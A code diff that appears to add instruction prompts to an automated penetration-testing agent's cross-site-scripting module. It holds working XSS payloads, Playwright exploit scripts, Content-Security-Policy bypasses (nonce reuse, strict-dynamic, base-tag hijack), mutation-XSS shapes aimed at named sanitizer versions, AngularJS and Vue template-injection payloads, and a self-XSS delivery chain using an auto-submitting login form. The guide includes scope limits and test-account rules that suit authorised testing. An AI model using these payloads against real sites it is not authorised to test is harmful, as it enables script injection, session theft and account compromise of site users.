@@ -349,10 +349,10 @@ captured = []
 page.on("dialog", lambda d: (captured.append({{"type": d.type, "message": d.message, "url": page.url}}), d.dismiss()))
 page.goto("http://TARGET/path?param=" + "<svg onload=alert(\\\\'XSS-PROOF\\\\')>")
 page.wait_for_timeout(3000)
-if captured:
+if any(c["message"] == "XSS-PROOF" for c in captured):
     print("XSS CONFIRMED:", captured)
 else:
-    print("No dialog fired -- payload did not execute")
+    print("NOT CONFIRMED: no dialog said exactly XSS-PROOF, the text your alert must have. Seen:", captured)
 '''
 execute_playwright({{"script": script}})
 ```
@@ -688,4 +688,107 @@ When the response has a `Content-Security-Policy` header, parse it FIRST:
 | Missing `frame-ancestors` | Frame the page from your origin and use postMessage attack |
 
 If CSP is `default-src 'none'; script-src 'none'` AND no upload, AND no JSONP, AND no template engine -- you're stuck. Document the CSP as the primary control and report XSS as defended.
+"""
+
+
+# =============================================================================
+# PROOF BY THE BROWSER (exploitation allowed, no stealth mode, execute_playwright allowed)
+#
+# Plain parts, unlike XSS_TOOLS: no str.format, so a brace is written once.
+# =============================================================================
+
+XSS_BROWSER_PROOF = r"""
+## THE PROOF: A PRODUCT ONLY CODE CAN PRINT
+
+In place of Step 6, unless a grader wants its `alert`. The task names a field for formatted text, a template, a policy or a self-XSS: after Step 1 and the phase change go straight to its section, that page only; no Step 2, 3, 3b, 3c, 7, 8. At most 200 requests in all. Nothing found: "not shown", end.
+
+One call per try, new numbers each time (`RUN`: a random lowercase word):
+```python
+import json, random, re
+from urllib.parse import quote
+a, b = random.sample(range(1000, 9999), 2)
+want, hits, got = str(a * b), [], []
+context.on("console", lambda m: hits.append(m.text)); context.on("requestfinished", lambda x: got.append(x))
+CODE = f"console.log({a}*{b}+origin)"
+# signed in: context.add_cookies(json.load(open("/tmp/xss-RUN-a.json"))["cookies"])
+r = page.goto("https://app.example.com/search?q=" + quote(f"<img src onerror={CODE}>"), wait_until="commit")
+page.wait_for_timeout(4000)
+def made(x):
+    try: return want in x.response().text()
+    except Exception: pass
+site = "/".join(page.url.split("/")[:3])
+print(a, b, "RAN", want + site in hits, "SERVER", any(map(made, got)), str([h for h in hits if h.startswith(want)] or hits)[:500])
+print(r.status, [h for h in r.headers.items() if re.search("security-policy|cache|^age", h[0])])
+```
+- **Proven**: RAN True in two calls, False for the section's control.
+- Product with `null` or a host out of scope, RAN True or not: a lead.
+- RAN False, SERVER True: `template_injection`. RAN False, your element is there: CODE = `document.title={a}*{b}+origin`, read `page.title()`.
+- `evaluate`, `set_content`, `add_script_tag`, `bypass_csp` prove nothing.
+
+**Signed in**: once per account (`-a`, `-b`), then `context.storage_state(path="/tmp/xss-RUN-a.json")`. Last step: `rm -f /tmp/xss-RUN*`.
+**Stored text**: a preview, else your own draft. First one harmless word: without cookies and as your second account it must not show, else no code: "not tested". After a saving click `page.wait_for_timeout(2000)`. Never a review, ticket, comment or public name: an open `<style>` or `<base>` breaks it for others. Share it with your SECOND test account only. Stored CODE keeps its numbers: open it with the SAME two. Put back what was there, show it.
+**Record** once and end, `chain_findings` in the same response: `vulnerability_confirmed`, `weakness` "xss", confidence 90 (a lead: 60), recon's lead in `related_finding_ids`; field, shape, version, policy, RAN; no cookie, token or password.
+"""
+
+XSS_CSP_BYPASS_EXTRA = r"""
+### More ways through a policy
+
+Read EVERY policy header and `<meta>` (it binds only what stands behind it): each one must allow the script; `Report-Only` blocks nothing. Where the table above says something else, this is right:
+- A nonce, a hash or `'strict-dynamic'` cancels `'unsafe-inline'`. `default-src 'none'` WITHOUT a `script-src` stops every script, `<base>` or not.
+- Its template rows need `'unsafe-eval'`; without it only step 3 of the section on templates.
+- `base-uri`, `form-action`, `frame-ancestors` do not fall back to `default-src`. One that is missing is no finding alone.
+
+| Gap | Your input | Control |
+|---|---|---|
+| the SAME nonce in three calls, not from a cache | `<script nonce=N>CODE</script>` | `nonce=x`. A nonce that changes is no use |
+| `'strict-dynamic'`, and a trusted script loads an address it reads from the page | that element with `data:text/javascript,CODE` | that address in a plain `<script src>`: blocked |
+| nonce or `'strict-dynamic'`, no `base-uri`, a relative `<script src>` BEHIND your input | `<base href="https://RUN.invalid/">` | without it the site's own script loads |
+
+For the last one, before `goto`: `context.route("https://RUN.invalid/**", lambda q: q.fulfill(content_type="text/javascript", body=CODE))`. The name belongs to nobody, the answer never leaves this browser. Reflected or in your own draft only. Proof: RAN and the policy in one call.
+"""
+
+XSS_MXSS_SANITIZER = r"""
+## FORMATTED TEXT AND SANITIZERS (mXSS)
+
+1. **Who cleans?** The browser: `page.evaluate("window.DOMPurify?.version")`, or `@license DOMPurify`. The server: its pages say it. A version is only a lead.
+2. **Control**: `<b>x</b><i onRUN=1>m</i><img src onerror=CODE>`. Bold stays, no ELEMENT keeps an `on...`. RAN: plain XSS (Step 4).
+3. **Harmless first**, the row of that sanitizer, then the last; no name known: each once. A shape with `<i onRUN=1>m</i>` for HIDDEN. `page.locator("[onRUN]").count()` 1: step 4. 0: the next one.
+4. Then `<img src onerror=CODE>` for HIDDEN.
+
+| Shape | Where |
+|---|---|
+| `<b title="</textarea>HIDDEN">x</b>`, or `noscript`, `xmp` | only if the output stands inside that element, cleaned on a SERVER: DOMPurify on jsdom before 3.3.2 |
+| `<math></p><style><!--</style>HIDDEN--></style></math>` | `math`, `p`, `style`, comments kept: bleach before 3.3.0 |
+| `<noscript><style></noscript>HIDDEN</style></noscript>`, or `<!--` and `-->` for the style tags | `noscript` kept: OWASP Java before 20260101.1, lxml_html_clean before 0.4.7 |
+| `<xmp>HIDDEN</xmp>` | sanitize-html 2.17.3 |
+| `<textarea></textarea/>HIDDEN` | `textarea` kept: sanitize-html before 2.17.6 |
+| `[img]x" onerror="CODE[/img]`, a link, a mention | the site changes the text AFTER cleaning |
+"""
+
+XSS_CSTI = r"""
+## TEMPLATES THE BROWSER EVALUATES (CSTI)
+
+AngularJS (`angular.version.full`), Vue (`Vue.version`). In a bundle no name shows: step 1 decides. HTML escaping leaves braces. React, Angular 2+ (`ng-version`): no templates, say so, end.
+1. `{{A*B}}`, your two numbers, as plain text; no product: once `[[A*B]]`, then those marks in 2. `page.inner_text("body")` has the product, SERVER False: evaluated. Control: `{A*B}` stays text.
+2. Code: `{{$emit.constructor('CODE')()}}` in Vue 2, 3 and AngularJS from 1.6. In 1.5.8 `{{x={'y':''.constructor.prototype};x['y'].charAt=[].join;$eval('x=1} } };CODE//');}}`; older: PortSwigger's cheat sheet.
+3. AngularJS with HTML allowed, also without `'unsafe-eval'`: `<input id=RUN ng-focus="$event.composedPath()|orderBy:'CODE'">` and `#RUN` behind the address. Vue needs `'unsafe-eval'`.
+Product, no code: a lead.
+"""
+
+XSS_DELIVERY_CHAINS = r"""
+## WHO ELSE WOULD RUN IT? (self-XSS)
+
+A value only you can place is a lead until a second person gets it: a new call without your cookies or your second test account, never a real user. Your page, in this browser only:
+```python
+own = "https://RUN.invalid"
+context.route(own + "/**", lambda q: q.fulfill(content_type="text/html", headers={"Referrer-Policy": "unsafe-url"}, body=PAGE))
+r = page.goto(own + "/?" + REF, wait_until="commit")
+page.wait_for_timeout(4000)
+```
+- **Stored, only you see it**: PAGE is a form with the sign-in of YOUR test account that submits itself; then the proof's `r = page.goto` to the page with the value. One try, last of all: some sites end your older session. RAN: proven. Refused: a lead. Claim nothing about their account.
+- **Only by POST**: PAGE posts the field.
+- **Cookie**: a URL of the site sets it, then the page, one call. `add_cookies`, `curl -b`: no proof. A sibling host: `account_takeover`.
+- **Referer**, never by `curl`: REF = `quote("<img src onerror=CODE>")`, PAGE = `<script>location="https://app.example.com/page?RUN"</script>`. It runs only where the site decodes `%3C`. User-Agent: no link sets it.
+- **A cached page** (a plain load first: `age`, a HIT): no code in a header or cookie, `web_cache_poisoning`.
+- **`data:`** in a link does nothing, in a frame it gives `null`. `javascript:` that runs on `page.click`: XSS.
 """
